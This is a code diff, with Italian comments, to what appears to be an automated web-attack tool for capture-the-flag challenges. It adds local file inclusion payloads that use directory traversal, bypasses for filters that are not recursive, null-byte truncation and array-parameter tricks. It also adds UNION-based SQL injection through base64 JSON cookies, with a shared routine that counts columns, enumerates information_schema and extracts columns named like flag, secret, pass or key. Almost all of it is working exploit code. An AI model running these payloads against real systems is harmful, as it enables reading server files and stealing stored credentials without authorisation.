@@ -646,11 +646,11 @@ def attack_lfi(start, inv, got):
         ext = extm.group(1) if extm else ""
         if not ext and not _FILEISH.search(k):
             continue                                 # non sembra un punto di inclusione file
-        def shoot(pay, note):
+        def shoot(pay, note, key=k):
             if budget[0] <= 0:
                 return True
             budget[0] -= 1
-            u = bu + "?" + urllib.parse.urlencode({k: pay})
+            u = bu + "?" + urllib.parse.urlencode({key: pay})   # \x00 -> %00, '/' -> %2F (il server ri-decodifica)
             _, _, bb, _ = http(u, note=note, timeout=8)
             _b64_decode_hits(grab, bb, note, got)
             return bool(got)
@@ -661,21 +661,32 @@ def attack_lfi(start, inv, got):
                     return got
         for f in _LFI_RAW:                           # file sensibili via traversal
             tail = f.lstrip("/")
+            noext = re.sub(r'\.[^./]+$', '', tail)   # tail senza estensione (per il null-byte)
             for depth in range(0, 8):
-                cands = [("../" * depth) + tail]
-                if depth:
-                    cands.append((".../" * depth) + tail)   # bypass se filtra '../' una volta
-                    cands.append(("..././" * depth) + tail)  # bypass str_replace('../','./') non ricorsivo
-                    cands.append(("....//" * depth) + tail)  # bypass str_replace('../','') non ricorsivo
+                prefixes = ["../" * depth]
+                if depth:                            # bypass di filtri anti-'../' NON ricorsivi
+                    prefixes += [".../" * depth,     # str_replace('../','.')  -> resta '../'
+                                 "..././" * depth,    # str_replace('../','./') -> resta '../'
+                                 "....//" * depth]    # str_replace('../','')   -> resta '../'
+                cands = []
+                for pre in prefixes:
+                    cands.append(pre + tail)
+                    if ext:                          # filtro "deve finire per .ext": applicalo a OGNI prefisso
+                        cands.append(pre + noext + ext)            # il bersaglio HA gia' quell'ext
+                        cands.append(pre + tail + "\x00" + ext)    # null-byte: il check vede .ext, PHP<5.3.4 tronca al \0
                 if f.startswith("/") and depth == 0:
-                    cands.append(f)                  # anche assoluto
-                if ext:
-                    # filtro "deve contenere .ext": il bersaglio spesso HA quell'estensione
-                    cands.append(("../" * depth) + re.sub(r'\.[^./]+$', '', tail) + ext)
-                    cands.append(("../" * depth) + tail + "%00" + ext)  # vecchi PHP
+                    cands.append(f)                  # path assoluto
+                    if ext:
+                        cands.append(f + "\x00" + ext)
                 for pay in dict.fromkeys(cands):
-                    if shoot(pay, f"lfi {pay[:34]}"):
+                    if shoot(pay, f"lfi {pay[:34]!r}"):
                         return got
+                # bypass di filtri che SCORRONO i char del path (es. vietano '.'): param come ARRAY
+                if depth in (1, 2, 3):               # 'k[]=../../flag' -> il for-of itera l'elemento intero, non i char
+                    for pay in dict.fromkeys([("../" * depth) + tail]
+                                             + ([f] if f.startswith("/") and depth == 1 else [])):
+                        if shoot(pay, f"lfi[] {pay[:28]!r}", key=k + "[]"):
+                            return got
         if budget[0] <= 0:
             break
     return got
@@ -1815,6 +1826,55 @@ def attack_json_cookie(start, got):
     return got
 
 
+def attack_cookie_sqli(start, got):
+    """Cookie = base64 di un JSON la cui identita'/campo finisce in una query SQL il
+    cui RISULTATO si riflette in pagina (es. login=base64({"ID":1}) -> 'Welcome X!').
+    Usa ogni campo scalare come punto d'iniezione e ci gira sopra il motore UNION
+    generale (attack_sqli_union). Generale: nessun nome di challenge, nessun payload
+    specifico. Si auto-disattiva se nessun cookie e' base64-di-JSON."""
+    grab = _grab(got)
+    budget = [60]
+    for c in list(_cj):
+        v = c.value or ""
+        if v.startswith("eyJ") and v.count(".") >= 2:
+            continue                                  # JWT -> attack_jwt
+        try:
+            obj = json.loads(b64d(v))
+        except Exception:
+            continue
+        if not isinstance(obj, dict) or not obj:
+            continue
+        orig = c.value
+        reflect = None                                # pagina dove il valore si riflette (scelta 1 volta)
+        for path in ("home.php", "index.php", "home", ""):
+            u = urllib.parse.urljoin(start, path)
+            st, _, bb, _ = http(u, note="cookie-sqli: pagina riflessa")
+            if st and st < 400 and bb:
+                reflect = u
+                break
+        if not reflect:
+            continue
+        for field, val in list(obj.items()):
+            if isinstance(val, (dict, list)):
+                continue
+
+            def send1(payload, field=field):
+                o = json.loads(b64d(orig))            # riparto sempre dal JSON originale
+                o[field] = payload
+                blob = json.dumps(o, separators=(",", ":")).encode()
+                c.value = base64.b64encode(blob).decode().rstrip("=")
+                _, _, bb, _ = http(reflect, note=f"cookie-sqli {c.name}.{field}", timeout=8)
+                return bb or ""
+
+            _union_probe(send1, grab, budget, got)
+            c.value = orig
+            if got:
+                return got
+            if budget[0] <= 0:
+                return got
+    return got
+
+
 def _letters_cred():
     """Credenziali di SOLE LETTERE: molti validator rifiutano le cifre
     ('Caratteri invalidi'), es. CMA."""
@@ -2504,6 +2564,65 @@ def _double_kw(s):
     return s
 
 
+def _union_probe(send1, grab, budget, got):
+    """Reflected UNION-SQLi su UN punto d'iniezione, qualunque esso sia.
+    send1(payload) -> body (la risposta dove il valore iniettato si riflette); grab
+    accumula la flag; budget[0] = tetto richieste condiviso. Trova ctx (stringa/numerico)
+    e n.colonne con marker CALCOLATI (il prodotto affiora solo se la UNION e' eseguita,
+    non se l'input e' solo echo), enumera information_schema, estrae le colonne flag-like.
+    Condiviso tra param/form (attack_sqli_union) e cookie base64-JSON (attack_cookie_sqli)."""
+    def fire(payload):
+        if budget[0] <= 0:
+            return None
+        budget[0] -= 1
+        return send1(payload) or ""
+    found = None
+    for ctx in ("", "'", "\""):                      # numerico, stringa-apice, stringa-doppio
+        pre = "-1" if ctx == "" else "zq7xk"         # prefisso che NON matcha righe (int: -1; stringa: token)
+        for ncol in range(1, 6):
+            cols = [f"{9001 + i}*{10007 + i * 13}" for i in range(ncol)]
+            prods = [str((9001 + i) * (10007 + i * 13)) for i in range(ncol)]
+            body = f"{pre}{ctx} UNION SELECT {','.join(cols)}-- -"
+            for pay in dict.fromkeys([body, _double_kw(body)]):
+                r = fire(pay)
+                if r is None:
+                    return got
+                if _SQLERR.search(r):
+                    continue
+                hit = next((i for i, p in enumerate(prods) if p in r), None)
+                if hit is not None:                  # prodotto presente -> UNION eseguita davvero
+                    found = (ctx, ncol, hit, pay != body)
+                    break
+            if found or budget[0] <= 0:
+                break
+        if found or budget[0] <= 0:
+            break
+    if not found:
+        return got
+    ctx, ncol, col, dbl = found
+
+    pre = "-1" if ctx == "" else "zq7xk"
+
+    def inject(expr, tail=""):
+        cc = ["NULL"] * ncol
+        cc[col] = expr
+        b = f"{pre}{ctx} UNION SELECT {','.join(cc)}{(' ' + tail) if tail else ''}-- -"
+        return _double_kw(b) if dbl else b
+
+    r = fire(inject("group_concat(table_name,0x3a,column_name)",
+                    "FROM information_schema.columns WHERE table_schema=database()"))
+    pairs = re.findall(r'([A-Za-z0-9_]+):([A-Za-z0-9_]+)', r or "")
+    pairs.sort(key=lambda tc: 0 if re.search(r'(?i)flag|secret|pass|key', tc[0] + tc[1]) else 1)
+    for tbl, coln in list(dict.fromkeys(pairs))[:8]:
+        r2 = fire(inject(coln, "FROM " + tbl))
+        if r2 is None:
+            break
+        grab(r2, f"sqli union {tbl}.{coln}")
+        if got:
+            return got
+    return got
+
+
 def attack_sqli_union(start, inv, pages, got):
     """UNION-based SQLi GENERALE con bypass blacklist (strip-once): trova n.colonne e
     colonna riflessa con marker, enumera information_schema, estrae la colonna/tabella
@@ -2529,9 +2648,6 @@ def attack_sqli_union(start, inv, pages, got):
                     targets.append(("form", ff, n, v))
 
     def send(kind, a, k, payload):
-        if budget[0] <= 0:
-            return ""
-        budget[0] -= 1
         if kind == "param":
             _, _, bb, _ = http(a + "?" + urllib.parse.urlencode({k: payload}),
                                note="sqli-union", timeout=8)
@@ -2546,52 +2662,11 @@ def attack_sqli_union(start, inv, pages, got):
         return bb or ""
 
     for kind, a, k, v in targets:
-        found = None
-        for ctx in ("'", "", "\""):                  # stringa o numerico
-            for ncol in range(1, 6):
-                # marker COMPUTATI a*b: l'esecuzione reale riflette il PRODOTTO, l'echo
-                # dell'input riflette 'a*b' -> distingue UNION eseguita da semplice echo.
-                cols = [f"{9001 + i}*{10007 + i * 13}" for i in range(ncol)]
-                prods = [str((9001 + i) * (10007 + i * 13)) for i in range(ncol)]
-                # prefisso NON-matchante (zq7xk): la query base non torna righe, cosi'
-                # la riga della UNION affiora in fetch() (altrimenti esce una riga reale).
-                body = f"zq7xk{ctx} UNION SELECT {','.join(cols)}-- -"
-                for pay in dict.fromkeys([body, _double_kw(body)]):
-                    r = send(kind, a, k, pay)
-                    if _SQLERR.search(r):            # errore: payload rotto/strippato
-                        continue
-                    hit = next((i for i, p in enumerate(prods) if p in r), None)
-                    if hit is not None:              # il PRODOTTO c'e' -> UNION ESEGUITA davvero
-                        found = (ctx, ncol, hit, pay != body)
-                        break
-                if found or budget[0] <= 0:
-                    break
-            if found or budget[0] <= 0:
-                break
-        if not found:
-            continue
-        ctx, ncol, col, dbl = found
-
-        def inject(expr, tail=""):
-            cols = ["NULL"] * ncol
-            cols[col] = expr
-            body = f"zq7xk{ctx} UNION SELECT {','.join(cols)}{(' ' + tail) if tail else ''}-- -"
-            return _double_kw(body) if dbl else body
-
-        # enumera tabella:colonna del db corrente, poi estrai le colonne 'flag-like'
-        r = send(kind, a, k, inject("group_concat(table_name,0x3a,column_name)",
-                                    "FROM information_schema.columns WHERE table_schema=database()"))
-        pairs = re.findall(r'([A-Za-z0-9_]+):([A-Za-z0-9_]+)', r)
-        pairs.sort(key=lambda tc: 0 if re.search(r'(?i)flag|secret|pass|key', tc[0] + tc[1]) else 1)
-        for tbl, coln in list(dict.fromkeys(pairs))[:8]:
-            # inject() raddoppia l'intero payload quando dbl: i nomi con 'flag' si
-            # auto-raddoppiano. Qui passiamo i nomi REALI in chiaro.
-            r2 = send(kind, a, k, inject(coln, "FROM " + tbl))
-            grab(r2, f"sqli union {tbl}.{coln}")
-            if got:
-                return got
         if budget[0] <= 0:
             break
+        _union_probe(lambda pay, kind=kind, a=a, k=k: send(kind, a, k, pay), grab, budget, got)
+        if got:
+            return got
     return got
 
 
@@ -2615,6 +2690,8 @@ def _auto_solve(start, inv, pages, got):
                       lambda: attack_time_cookie(start, got)),
                      ("cookie base64/JSON (is_admin, prezzi)",
                       lambda: attack_json_cookie(start, got)),
+                     ("SQLi in campo di cookie base64/JSON riflesso (UNION)",
+                      lambda: attack_cookie_sqli(start, got)),
                      ("confusione di tipo: password[] / campo[$ne] (NoSQL)",
                       lambda: attack_type_juggle(start, inv, got)),
                      ("SQL injection (login user+pass incluso)",
